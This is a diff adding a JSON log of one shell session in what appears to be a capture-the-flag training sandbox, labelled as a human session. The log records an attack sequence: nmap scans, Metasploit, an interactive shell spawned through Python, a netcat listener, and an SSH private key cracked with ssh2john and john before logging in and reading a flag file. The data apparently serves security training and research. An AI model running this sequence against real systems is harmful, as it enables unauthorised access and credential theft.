@@ -1,0 +1,380 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-44-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594797942.683083,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap --help",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -v 172.18.1.5",
+   "t_start": 76.35795402526855,
+   "t_enter": 76.35795402526855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "msfconsole",
+   "t_start": 181.36072993278503,
+   "t_enter": 181.36072993278503,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "cd .ssh",
+   "t_start": 908.696033000946,
+   "t_enter": 908.696033000946,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls",
+   "t_start": 909.5119359493256,
+   "t_enter": 909.5119359493256,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ls -la",
+   "t_start": 911.8875889778137,
+   "t_enter": 911.8875889778137,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "ssh-keygen -t rsa",
+   "t_start": 947.945394039154,
+   "t_enter": 947.945394039154,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "python -c 'import subprocess; p=subprocess.call([\"/bin/sh\",\"-i\"]);'",
+   "t_start": 1950.086837053299,
+   "t_enter": 1950.086837053299,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nc -nvlp 225",
+   "t_start": 1965.0872130393982,
+   "t_enter": 1965.0872130393982,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cd .",
+   "t_start": 2763.879324913025,
+   "t_enter": 2763.879324913025,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "cd ..",
+   "t_start": 2765.5550899505615,
+   "t_enter": 2765.5550899505615,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "ls -la",
+   "t_start": 2766.543916940689,
+   "t_enter": 2766.543916940689,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ls",
+   "t_start": 2769.024281024933,
+   "t_enter": 2769.024281024933,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ls -la",
+   "t_start": 2771.277256965637,
+   "t_enter": 2771.277256965637,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ls -a",
+   "t_start": 2773.4230999946594,
+   "t_enter": 2773.4230999946594,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "ls -l",
+   "t_start": 2775.379128932953,
+   "t_enter": 2775.379128932953,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ssh eve@10.1.17.4 --help",
+   "t_start": 2791.006192922592,
+   "t_enter": 2791.006192922592,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ssh -i eve.key eve@10.1.17.4",
+   "t_start": 2817.246819972992,
+   "t_enter": 2817.246819972992,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "chown key.eve 0644",
+   "t_start": 2833.528555870056,
+   "t_enter": 2833.528555870056,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "chmod key.eve 0644",
+   "t_start": 2843.206645965576,
+   "t_enter": 2843.206645965576,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "chmod 0644 key.eve",
+   "t_start": 2854.2479059696198,
+   "t_enter": 2854.2479059696198,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "ls",
+   "t_start": 2857.877786874771,
+   "t_enter": 2857.877786874771,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "chmod 0644 eve.key",
+   "t_start": 2863.881852865219,
+   "t_enter": 2863.881852865219,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ssh -i eve.key eve@10.1.17.4",
+   "t_start": 2868.1228828430176,
+   "t_enter": 2868.1228828430176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "sudo ssh -i eve.key eve@10.1.17.4",
+   "t_start": 2880.9521589279175,
+   "t_enter": 2880.9521589279175,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "chmod 0700 eve.key",
+   "t_start": 2906.3969118595123,
+   "t_enter": 2906.3969118595123,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ssh -i eve.key eve@10.1.17.4",
+   "t_start": 2909.067229986191,
+   "t_enter": 2909.067229986191,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "ssh2john eve.key > eve.hash",
+   "t_start": 2936.5556960105896,
+   "t_enter": 2936.5556960105896,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "locate ssh2john.py",
+   "t_start": 2951.4018728733063,
+   "t_enter": 2951.4018728733063,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python ssh2john.py eve.key > eve.hash",
+   "t_start": 2965.3876688480377,
+   "t_enter": 2965.3876688480377,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 2968.435914993286,
+   "t_enter": 2968.435914993286,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cat eve.hash",
+   "t_start": 2972.4657390117645,
+   "t_enter": 2972.4657390117645,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "john eve.hash -wordlist=rockyou.txt",
+   "t_start": 2983.203978061676,
+   "t_enter": 2983.203978061676,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "locate rockyou.txt",
+   "t_start": 2996.857524871826,
+   "t_enter": 2996.857524871826,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "john eve.hash -wordlist=/usr/share/wordlists/rockyou.txt",
+   "t_start": 3006.49111700058,
+   "t_enter": 3006.49111700058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ssh -i eve.key eve@10.1.17.4",
+   "t_start": 3040.938451051712,
+   "t_enter": 3040.938451051712,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "ls",
+   "t_start": 3145.9670979976654,
+   "t_enter": 3145.9670979976654,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "ls -la",
+   "t_start": 3148.5246019363403,
+   "t_enter": 3148.5246019363403,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "cd top-secret/",
+   "t_start": 3154.646236896515,
+   "t_enter": 3154.646236896515,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "ls -la",
+   "t_start": 3156.2879889011383,
+   "t_enter": 3156.2879889011383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "cat flag.txt",
+   "t_start": 3159.8436319828033,
+   "t_enter": 3159.8436319828033,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
